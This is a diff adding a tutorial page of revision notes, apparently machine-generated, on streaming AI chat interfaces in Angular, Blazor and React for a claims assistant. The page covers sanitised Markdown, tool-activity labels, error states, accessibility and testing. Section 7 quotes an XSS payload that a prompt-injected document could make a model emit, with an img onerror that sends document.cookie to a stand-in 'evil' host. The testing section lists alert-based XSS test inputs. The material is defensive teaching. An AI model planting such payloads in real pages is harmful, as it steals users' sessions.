+            @if (m.role === &#39;assistant&#39;) { &lt;span class=&quot;ai-label&quot;&gt;AI-generated draft&lt;/span&gt; }
+            @for (t of m.tools; track t.name) {
+              &lt;p class=&quot;tool-activity&quot;&gt;{{ t.status === &#39;started&#39; ? t.label + &#39;…&#39; : &#39;Done: &#39; + t.label }}&lt;/p&gt;
+            }
+            &lt;div [innerHTML]=&quot;m.content | markdown&quot;&gt;&lt;/div&gt;
+            @for (c of m.citations; track c.id) {
+              &lt;a class=&quot;chip&quot; [href]=&quot;c.url&quot; target=&quot;_blank&quot; rel=&quot;noopener&quot;&gt;{{ c.title }}&lt;/a&gt;
+            }
+            @if (m.status === &#39;error&#39;) {
+              &lt;p role=&quot;alert&quot;&gt;{{ m.error }} &lt;button (click)=&quot;chat.retry()&quot;&gt;Retry&lt;/button&gt;&lt;/p&gt;
+            }
+          &lt;/li&gt;
+        }
+      &lt;/ol&gt;
+      &lt;div class=&quot;sr-only&quot; aria-live=&quot;polite&quot;&gt;{{ chat.busy() ? &#39;Assistant is responding&#39; : &#39;&#39; }}&lt;/div&gt;
+      &lt;form (ngSubmit)=&quot;submit()&quot;&gt;
+        &lt;label for=&quot;q&quot; class=&quot;sr-only&quot;&gt;Ask about a policy or claim&lt;/label&gt;
+        &lt;textarea id=&quot;q&quot; name=&quot;q&quot; [(ngModel)]=&quot;input&quot; rows=&quot;2&quot;&gt;&lt;/textarea&gt;
+        @if (chat.busy()) { &lt;button type=&quot;button&quot; (click)=&quot;chat.stop()&quot;&gt;Stop&lt;/button&gt; }
+        @else { &lt;button type=&quot;submit&quot; [disabled]=&quot;!input.trim()&quot;&gt;Send&lt;/button&gt; }
+      &lt;/form&gt;
+    &lt;/section&gt;`,
+})
+export class AssistantChatComponent {
+  chat = inject(AssistantChatService);
+  input = &#39;&#39;;
+  submit() { if (this.input.trim()) { this.chat.send(this.input.trim()); this.input = &#39;&#39;; } }
+}
+</code></pre>
+<p>The <code>markdown</code> pipe converts and sanitises (section 7). Angular&#39;s <code>[innerHTML]</code> binding also sanitises by default, which is a useful second layer; never bypass it with <code>bypassSecurityTrustHtml</code> on model output.</p>
+<h2>6. Blazor: Streaming with HttpClient</h2>
+<p>In Blazor WebAssembly, <code>HttpClient</code> can stream the response if you ask for it. In Blazor Server (interactive server), you can skip HTTP altogether and call <code>IChatClient.GetStreamingResponseAsync</code> directly in the component, since the code runs on the server.</p>
+<pre><code class="language-csharp">// AssistantChat.razor (Blazor WebAssembly, code-behind style shown in one fence)
+@using System.Net.Http.Json
+@using System.Text.Json
+@using Microsoft.AspNetCore.Components.WebAssembly.Http
+@inject HttpClient Http
+
+&lt;section aria-label=&quot;Claims Assistant&quot;&gt;
+    @foreach (var m in messages)
+    {
+        &lt;div class=&quot;msg msg-@m.Role&quot;&gt;
+            @if (m.Role == &quot;assistant&quot;) { &lt;span class=&quot;ai-label&quot;&gt;AI-generated draft&lt;/span&gt; }
+            @((MarkupString)SafeMarkdown.ToHtml(m.Content))
+            @foreach (var c in m.Citations) { &lt;a class=&quot;chip&quot; href=&quot;@c.Url&quot;&gt;@c.Title&lt;/a&gt; }
+        &lt;/div&gt;
+    }
+    &lt;div class=&quot;sr-only&quot; aria-live=&quot;polite&quot;&gt;@(busy ? &quot;Assistant is responding&quot; : &quot;&quot;)&lt;/div&gt;
+    &lt;textarea @bind=&quot;input&quot; aria-label=&quot;Ask about a policy or claim&quot;&gt;&lt;/textarea&gt;
+    @if (busy) { &lt;button @onclick=&quot;Stop&quot;&gt;Stop&lt;/button&gt; }
+    else { &lt;button @onclick=&quot;Send&quot; disabled=&quot;@string.IsNullOrWhiteSpace(input)&quot;&gt;Send&lt;/button&gt; }
+&lt;/section&gt;
+
+@code {
+    record Citation(string Id, string Title, string Url);
+    class Msg { public string Role = &quot;&quot;; public string Content = &quot;&quot;; public List&lt;Citation&gt; Citations = new(); }
+
+    List&lt;Msg&gt; messages = new();
+    string input = &quot;&quot;;
+    bool busy;
+    CancellationTokenSource? cts;
+
+    async Task Send()
+    {
+        messages.Add(new Msg { Role = &quot;user&quot;, Content = input });
+        var bot = new Msg { Role = &quot;assistant&quot; };
+        messages.Add(bot);
+        input = &quot;&quot;; busy = true; cts = new();
+
+        var request = new HttpRequestMessage(HttpMethod.Post, &quot;api/assistant/chat/stream&quot;)
+        {
+            Content = JsonContent.Create(new { messages = messages.SkipLast(1).Select(m =&gt; new { role = m.Role, content = m.Content }) })
+        };
+        request.SetBrowserResponseStreamingEnabled(true);   // WASM: don&#39;t buffer the body
+
+        try
+        {
+            using var res = await Http.SendAsync(request, HttpCompletionOption.ResponseHeadersRead, cts.Token);
+            res.EnsureSuccessStatusCode();
+            using var reader = new StreamReader(await res.Content.ReadAsStreamAsync(cts.Token));
+
+            string? evt = null;
+            while (await reader.ReadLineAsync(cts.Token) is { } line)
+            {
+                if (line.StartsWith(&quot;event:&quot;)) evt = line[6..].Trim();
+                else if (line.StartsWith(&quot;data:&quot;))
+                {
+                    using var doc = JsonDocument.Parse(line[5..]);
+                    if (evt == &quot;delta&quot;) bot.Content += doc.RootElement.GetProperty(&quot;text&quot;).GetString();
+                    else if (evt == &quot;citation&quot;)
+                        bot.Citations.Add(doc.RootElement.Deserialize&lt;Citation&gt;(new JsonSerializerOptions(JsonSerializerDefaults.Web))!);
+                    StateHasChanged();
+                }
+            }
+        }
+        catch (OperationCanceledException) { bot.Content += &quot;\n\n*(stopped)*&quot;; }
+        catch (HttpRequestException ex) { bot.Content = $&quot;Something went wrong: {ex.StatusCode}. Please retry.&quot;; }
+        finally { busy = false; }
+    }
+
+    void Stop() =&gt; cts?.Cancel();
+}
+</code></pre>
+<p><code>SafeMarkdown.ToHtml</code> would use a library such as Markdig with raw HTML disabled plus an HTML sanitiser (for example <code>HtmlSanitizer</code>/Ganss.Xss; check current package names). Casting to <code>MarkupString</code> renders HTML unescaped, so the sanitising step is not optional.</p>
+<h2>7. Rendering Markdown Safely</h2>
+<p>Models often reply in Markdown (lists, bold, tables). Rendering it makes answers readable, but model output is <strong>untrusted input</strong>. A prompt-injected policy document could make the model emit <code>&lt;img src=x onerror=&quot;fetch(&#39;https://evil/?c=&#39;+document.cookie)&quot;&gt;</code>. If you insert that as raw HTML, you&#39;ve built a cross-site scripting (XSS) hole.</p>
+<p><strong>Rules:</strong></p>
+<ul>
+<li><strong>Never</strong> <code>dangerouslySetInnerHTML={{ __html: modelOutput }}</code> in React, <code>bypassSecurityTrustHtml</code> in Angular or <code>(MarkupString)rawModelOutput</code> in Blazor.</li>
+<li>Use a Markdown renderer with <strong>raw HTML disabled</strong> and a <strong>sanitiser</strong> that allow-lists tags (p, ul, li, strong, em, code, pre, table) and strips scripts, event handlers and <code>javascript:</code> URLs.</li>
+<li>Make links safe: <code>rel=&quot;noopener noreferrer&quot;</code>, and consider allowing only your own domains (policy pages) as link targets. Unknown links can be shown as text.</li>
+<li>Don&#39;t render model-supplied images by default: an image URL can leak data via query strings.</li>
+</ul>
+<pre><code class="language-ts">// markdown.pipe.ts (Angular)
+import { Pipe, PipeTransform } from &#39;@angular/core&#39;;
+import { marked } from &#39;marked&#39;;
+import DOMPurify from &#39;dompurify&#39;;
+
+@Pipe({ name: &#39;markdown&#39;, standalone: true })
+export class MarkdownPipe implements PipeTransform {
+  transform(md: string): string {
+    const html = marked.parse(md ?? &#39;&#39;, { async: false }) as string;
+    return DOMPurify.sanitize(html, {
+      ALLOWED_TAGS: [&#39;p&#39;, &#39;br&#39;, &#39;strong&#39;, &#39;em&#39;, &#39;ul&#39;, &#39;ol&#39;, &#39;li&#39;, &#39;code&#39;, &#39;pre&#39;, &#39;table&#39;, &#39;thead&#39;, &#39;tbody&#39;, &#39;tr&#39;, &#39;th&#39;, &#39;td&#39;, &#39;a&#39;, &#39;h3&#39;, &#39;h4&#39;],
+      ALLOWED_ATTR: [&#39;href&#39;],
+    });
+  }
+}
+</code></pre>
+<p><strong>Streaming and Markdown:</strong> half-finished Markdown (an open code fence) can render oddly mid-stream. That&#39;s fine; it settles when the stream completes. Some teams render plain text while streaming and switch to Markdown at <code>done</code>.</p>
+<h2>8. Tool Activity, Errors and Rate Limits</h2>
+<p><strong>Tool activity.</strong> When the assistant calls <code>GetClaimStatus(1002)</code>, a 2–3 second pause with no text feels broken. Show a status line instead:</p>
+<table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Label shown</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>GetClaimStatus</code></td>
+<td>Looking up claim 1002…</td>
+</tr>
+<tr>
+<td><code>GetPolicyLimits</code></td>
+<td>Checking Gold policy limits…</td>
+</tr>
+<tr>
+<td><code>ListPendingClaims</code></td>
+<td>Listing pending claims for City Care…</td>
+</tr>
+<tr>
+<td>RAG search</td>
+<td>Searching policy documents…</td>
+</tr>
+</tbody></table>
+<p>Generate the label <strong>on the server</strong> from a fixed map, not from the model&#39;s text, so it is trustworthy and contains no injected content. Don&#39;t show raw arguments that may include PII.</p>
+<p><strong>Error states to design:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Situation</th>
+<th>What the user sees</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Network drop mid-stream</td>
+<td>Partial answer kept, &quot;Connection lost&quot; + Retry</td>
+</tr>
+<tr>
+<td>429 rate limit</td>
+<td>&quot;The assistant is busy, try again in N seconds&quot; (from <code>Retry-After</code>), Send disabled with countdown</td>
+</tr>
+<tr>
+<td>Content filter / blocked</td>
+<td>&quot;This request couldn&#39;t be processed automatically. Please review manually.&quot;</td>
+</tr>
+<tr>
+<td>401</td>
+<td>Silent token refresh, then retry once; otherwise redirect to sign-in</td>
+</tr>
+<tr>
+<td>Model said &quot;I don&#39;t know&quot;</td>
+<td>Not an error: show it normally; it&#39;s the correct grounded behaviour</td>
+</tr>
+<tr>
+<td>Server 500</td>
+<td>Generic message + a support reference (trace ID), never a stack trace</td>
+</tr>
+</tbody></table>
+<h2>9. A Citations Panel</h2>
+<p>Chips are compact; a side panel lets officers check sources without losing their place.</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant O as Claims officer
+    participant UI as Claims Portal
+    participant API as Claims API
+    O-&gt;&gt;UI: Clicks chip &quot;Gold Policy 4.2&quot;
+    UI-&gt;&gt;API: GET /api/policies/gold/sections/4.2
+    API--&gt;&gt;UI: Section text and PDF page number
+    UI--&gt;&gt;O: Side panel with highlighted passage and Open PDF link
+</code></pre>
+<ul>
+<li>Show the <strong>exact chunk</strong> the answer used, highlighted, plus a link to the PDF page (<code>policy.pdf#page=12</code>).</li>
+<li>If the cited section no longer exists (policy updated), say so; it&#39;s a signal the index is stale.</li>
+<li>Fetch citation content from your API with the user&#39;s permissions; don&#39;t trust a URL the model typed.</li>
+</ul>
+<h2>10. Accessibility, Keyboard and Mobile</h2>
+<p><strong>Accessibility:</strong></p>
+<ul>
+<li>Put an <code>aria-live=&quot;polite&quot;</code> region near the chat that announces <strong>status</strong> (&quot;Assistant is responding&quot;, &quot;Response complete&quot;). Announcing every token makes screen readers babble.</li>
+<li>After the response completes, let users move focus to the new message (a &quot;Jump to answer&quot; link, or focus the message container with <code>tabindex=&quot;-1&quot;</code>).</li>
+<li>All buttons (Stop, Retry, Copy, feedback, chips) are real <code>&lt;button&gt;</code> elements with text or <code>aria-label</code>.</li>
+<li>Errors use <code>role=&quot;alert&quot;</code>.</li>
+<li>Respect <code>prefers-reduced-motion</code> for the typing animation.</li>
+<li>Colour contrast for the &quot;AI-generated&quot; label and chips.</li>
+</ul>
+<p><strong>Keyboard:</strong> Enter to send, Shift+Enter for a new line, Escape to stop streaming, Up arrow in an empty box to edit the last message, visible focus rings.</p>
+<p><strong>Mobile layout:</strong> input fixed to the bottom with the safe-area inset, chat log scrolls above it; the citations panel becomes a bottom sheet; auto-scroll to the newest token <strong>only if</strong> the user is already at the bottom (don&#39;t yank them away while they read earlier text).</p>
+<pre><code class="language-css">.chat { display: flex; flex-direction: column; height: 100dvh; }
+.chat-log { flex: 1; overflow-y: auto; }
+.chat-input { position: sticky; bottom: 0; padding-bottom: env(safe-area-inset-bottom); }
+@media (prefers-reduced-motion: reduce) { .typing { animation: none; } }
+</code></pre>
+<h2>11. Saving Conversations</h2>
+<p>Officers want to come back to yesterday&#39;s thread about claim 1002. Options:</p>
+<table>
+<thead>
+<tr>
+<th>Approach</th>
+<th>Pros</th>
+<th>Cons</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Browser <code>localStorage</code></td>
+<td>Simple</td>
+<td>Lost across devices; PHI sitting in the browser</td>
+</tr>
+<tr>
+<td>Server-side (SQL table <code>Conversations</code>, <code>ConversationMessages</code>)</td>
+<td>Searchable, auditable, multi-device</td>
+<td>Must secure, retain and delete properly</td>
+</tr>
+<tr>
+<td>Don&#39;t save</td>
+<td>Lowest risk</td>
+<td>Less convenient</td>
+</tr>
+</tbody></table>
+<p>For claims data, <strong>server-side with retention rules</strong> is usually right: store per user, link to the claim ID, apply the same access control as the claim, set a retention period and support deletion. See &quot;Memory &amp; Conversation State&quot; and &quot;Protecting Sensitive Data (PII &amp; PHI)&quot; in the Security section. Avoid storing PHI in <code>localStorage</code>.</p>
+<h2>12. Chat UI Kits</h2>
+<p>You don&#39;t have to hand-build everything. At the time of writing there are several options (hedged: names, maturity and licences change):</p>
+<ul>
+<li>Microsoft&#39;s Fluent UI has had Copilot-style chat components in preview, and .NET templates (for example the AI Chat Web App template, <code>dotnet new aichatweb</code>) include a Blazor chat UI you can learn from.</li>
+<li>The Vercel AI SDK (React hooks such as <code>useChat</code>) and other open-source chat component libraries for React/Angular.</li>
+</ul>
+<p>Check each kit&#39;s streaming protocol: many expect their own server format, so you may need an adapter or to emit that format from ASP.NET Core. Whatever you use, keep the safety rules from section 7.</p>
+<h2>13. Testing the UI</h2>
+<ul>
+<li><strong>Unit-test the SSE parser</strong> with chunk boundaries in awkward places (split mid-event, multiple events in one chunk).</li>
+<li><strong>Mock the API</strong>: Mock Service Worker (MSW) in React/Angular tests can return a <code>ReadableStream</code> that emits events with delays, so you can test streaming, stop, tool labels and errors deterministically.</li>
+<li><strong>Playwright end-to-end</strong>: route <code>/api/assistant/chat/stream</code> to a fixture stream; assert the typing indicator, final text, citation chip and that Stop works.</li>
+<li><strong>XSS test</strong>: feed <code>&lt;img src=x onerror=alert(1)&gt;</code> and <code>[click](javascript:alert(1))</code> as model output and assert nothing executes and the link is stripped.</li>
+<li><strong>Accessibility</strong>: axe checks in Playwright; manual screen reader pass.</li>
+</ul>
+<pre><code class="language-ts">// sse.spec.ts (Vitest/Jest)
+import { readSse } from &#39;./sse&#39;;
+
+function streamOf(...chunks: string[]): Response {
+  const enc = new TextEncoder();
+  const body = new ReadableStream({ start(c) { chunks.forEach(x =&gt; c.enqueue(enc.encode(x))); c.close(); } });
+  return new Response(body);
+}
+
+it(&#39;handles events split across chunks&#39;, async () =&gt; {
+  const res = streamOf(&#39;event: delta\ndata: {&quot;te&#39;, &#39;xt&quot;:&quot;Hi&quot;}\n\nevent: done\ndata: {}\n\n&#39;);
+  const events = [];
+  for await (const e of readSse(res)) events.push(e);
+  expect(events).toEqual([
+    { event: &#39;delta&#39;, data: &#39;{&quot;text&quot;:&quot;Hi&quot;}&#39; },
+    { event: &#39;done&#39;, data: &#39;{}&#39; },
+  ]);
+});
+</code></pre>
+<h2>14. Practice</h2>
+<ol>
+<li><strong>Easy: AI label and copy.</strong> Add an &quot;AI-generated draft&quot; label and a Copy button to every completed assistant message.
+<em>Hints:</em> only show Copy when <code>status === &#39;done&#39;</code>. <em>Solution sketch:</em> conditional render in <code>MessageView</code>; <code>navigator.clipboard.writeText</code>.</li>
+<li><strong>Easy: Escape to stop.</strong> Make the Escape key stop streaming.
+<em>Hints:</em> a <code>keydown</code> listener on the chat section. <em>Solution sketch:</em> <code>if (e.key === &#39;Escape&#39; &amp;&amp; busy) stop();</code>.</li>
+<li><strong>Medium: parser tests.</strong> Write tests for three events in one chunk, a multi-line <code>data:</code> event and an empty stream.
+<em>Hints:</em> reuse <code>streamOf</code>. <em>Solution sketch:</em> assert event arrays; empty stream yields nothing.</li>
+<li><strong>Medium: rate-limit countdown.</strong> On 429, disable Send and show a countdown from <code>Retry-After</code>.
+<em>Hints:</em> <code>setInterval</code> in an effect, cleared at zero. <em>Solution sketch:</em> store <code>retryAt</code> timestamp; derive seconds remaining.</li>
+<li><strong>Hard: citations panel.</strong> Build a side panel that fetches <code>/api/policies/{id}/sections/{section}</code> and highlights the cited passage; bottom sheet on mobile.
+<em>Hints:</em> CSS media query to switch layout; fetch with the user&#39;s token. <em>Solution sketch:</em> panel component with loading/error states; <code>&lt;mark&gt;</code> around the cited chunk.</li>
+<li><strong>Hard: XSS-proof rendering.</strong> Write a Playwright test that feeds malicious Markdown via a mocked stream and asserts no dialog appears and no <code>javascript:</code> href exists.
+<em>Hints:</em> <code>page.on(&#39;dialog&#39;)</code>, <code>page.locator(&#39;a[href^=&quot;javascript:&quot;]&#39;)</code>. <em>Solution sketch:</em> fail the test on any dialog; locator count is 0.</li>
+</ol>
+<h2>15. Important Points, Cheat Sheet, Checklist and Interview Questions</h2>
+<p><strong>Important points</strong></p>
+<ul>
+<li>Stream answers; show a typing indicator until the first token; always offer Stop and Retry.</li>
+<li>Use <code>fetch</code> + <code>response.body.getReader()</code> for POST-based SSE; buffer until <code>\n\n</code> to get whole events.</li>
+<li><code>AbortController</code> implements Stop and also cancels the server&#39;s work via the request&#39;s cancellation token.</li>
+<li>Model output is untrusted: render Markdown with raw HTML disabled and sanitise; never use <code>dangerouslySetInnerHTML</code>/<code>bypassSecurityTrustHtml</code>/raw <code>MarkupString</code>.</li>
+<li>Citations should be clickable and open the exact source passage fetched from your API.</li>
+<li>Tool activity labels come from a server-side map, not model text, and contain no PII.</li>
+<li><code>aria-live</code> announces status, not tokens; keyboard shortcuts and visible focus matter.</li>
+<li>Label AI output as a draft; no decision buttons in the chat.</li>
+<li>Store conversations server-side with access control and retention if they contain PHI.</li>
+</ul>
+<p><strong>Cheat sheet</strong></p>
+<pre><code class="language-ts">const ctrl = new AbortController();
+const res = await fetch(url, { method: &#39;POST&#39;, body, headers, signal: ctrl.signal });
+const reader = res.body!.getReader(); const dec = new TextDecoder(); let buf = &#39;&#39;;
+// loop: buf += dec.decode(value, { stream: true }); split on &#39;\n\n&#39;; parse &#39;event:&#39; / &#39;data:&#39;
+ctrl.abort();                                   // Stop
+// React:   &lt;ReactMarkdown rehypePlugins={[rehypeSanitize]}&gt;{text}&lt;/ReactMarkdown&gt;
+// Angular: [innerHTML]=&quot;text | markdown&quot;  (marked + DOMPurify)
+// Blazor:  request.SetBrowserResponseStreamingEnabled(true); HttpCompletionOption.ResponseHeadersRead
+// A11y:    &lt;div aria-live=&quot;polite&quot;&gt;{status}&lt;/div&gt;, role=&quot;alert&quot; for errors
+</code></pre>
+<p><strong>Checklist</strong></p>
+<ul>
+<li><input disabled="" type="checkbox"> Streaming with typing indicator, Stop, Retry, Edit last message</li>
+<li><input disabled="" type="checkbox"> Copy, feedback buttons with trace ID, &quot;AI-generated&quot; label</li>
+<li><input disabled="" type="checkbox"> Citations as chips opening the source passage</li>
+<li><input disabled="" type="checkbox"> Tool activity labels from the server</li>
+<li><input disabled="" type="checkbox"> Safe Markdown rendering; XSS test passes</li>
+<li><input disabled="" type="checkbox"> 429, 401, content filter, network and 500 states designed</li>
+<li><input disabled="" type="checkbox"> <code>aria-live</code> status, keyboard shortcuts, focus management, reduced motion</li>
+<li><input disabled="" type="checkbox"> Mobile layout with sticky input and smart auto-scroll</li>
+<li><input disabled="" type="checkbox"> Conversation storage decided (server-side with retention for PHI)</li>
+<li><input disabled="" type="checkbox"> SSE parser unit tests and Playwright tests with mocked streams</li>
+</ul>
+<p><strong>Interview questions (short answers)</strong></p>
+<ol>
+<li><strong>Why stream LLM responses?</strong> Time to first token is much shorter than total time, so the app feels responsive and users can stop early.</li>
+<li><strong>Why not <code>EventSource</code> for the chat?</strong> It only does GET and can&#39;t send a body or auth header; <code>fetch</code> with a stream reader supports POST.</li>
+<li><strong>Why buffer when parsing SSE?</strong> Network chunks don&#39;t align with event boundaries; events end with a blank line.</li>
+<li><strong>How does a Stop button work end to end?</strong> <code>AbortController.abort()</code> cancels the fetch; ASP.NET Core signals <code>RequestAborted</code>, cancelling the model call.</li>
+<li><strong>Why is rendering model Markdown risky?</strong> Output can contain HTML/script via prompt injection; unsanitised it becomes XSS.</li>
+<li><strong>How do you render it safely?</strong> Markdown renderer with raw HTML off + allow-list sanitiser (DOMPurify, rehype-sanitize), safe links, no remote images.</li>
+<li><strong>How should screen readers handle streamed text?</strong> Announce status changes in an <code>aria-live=&quot;polite&quot;</code> region, not every token; let users jump to the finished answer.</li>
+<li><strong>Why show tool activity?</strong> Explains pauses and builds trust; labels should come from the server, not the model.</li>
+<li><strong>How do you handle a 429 in the UI?</strong> Friendly message, read <code>Retry-After</code>, disable Send with a countdown.</li>
+<li><strong>Where should conversations be stored for claims data?</strong> Server-side with the same access control as the claim, retention and deletion; not localStorage.</li>
+<li><strong>Why an &quot;AI-generated&quot; label?</strong> Transparency: users must know it&#39;s a draft to verify, not a decision.</li>
+<li><strong>How do you test streaming UIs?</strong> Unit-test the parser with odd chunk boundaries; mock streams with MSW or Playwright routes; assert stop, errors, citations.</li>
+<li><strong>Why batch token updates in React?</strong> Re-rendering on every token can jank long answers; flush on animation frames.</li>
+</ol>
+</article>
+          <p class="credit-line">Notes generated using Claude (Anthropic), for revision · <a href="../../credits/">Credits</a></p>
+          <nav class="pager"><a class="prev" href="../../ai/deploying-ai-apps-to-azure/"><small>← Previous</small>Deploying AI Apps to Azure</a>
+          <a class="next" href="../../ai/running-models-locally-and-small-models/"><small>Next →</small>Running Models Locally &amp; Small Models</a></nav></div></main>
+      <footer class="site-footer">Made with <span class="heart" aria-label="love">♥</span> by <strong>Rohit R</strong><span class="footer-sep">·</span><a href="../../credits/">Credits</a><span class="footer-sep">·</span><a href="https://github.com/rohit-rambade/exec-recall" target="_blank" rel="noopener">Contribute on GitHub</a></footer>
+    </div>
+    <aside class="toc" id="toc"></aside>
+  </div>
+  <div class="scrim" id="scrim"></div>
+
+  <div class="search-modal" id="searchModal" hidden>
+    <div class="search-box">
+      <div class="search-input-row">
+        <svg viewBox="0 0 24 24" width="18" height="18"><circle cx="11" cy="11" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path d="m20 20-3.5-3.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+        <input id="searchInput" type="search" placeholder="Search topics, headings and content…" autocomplete="off">
+        <kbd>Esc</kbd>
+      </div>
+      <div class="search-results" id="searchResults"></div>
+    </div>
+  </div>
+
+  <button class="to-top" id="toTop" aria-label="Back to top">↑</button>
+
+  <script src="../../assets/vendor/marked.min.js"></script>
+  <script src="../../assets/vendor/highlight.min.js"></script>
+  <script src="../../site-data.js"></script>
+  <script src="../../assets/app.js"></script>
+</body>
+</html>
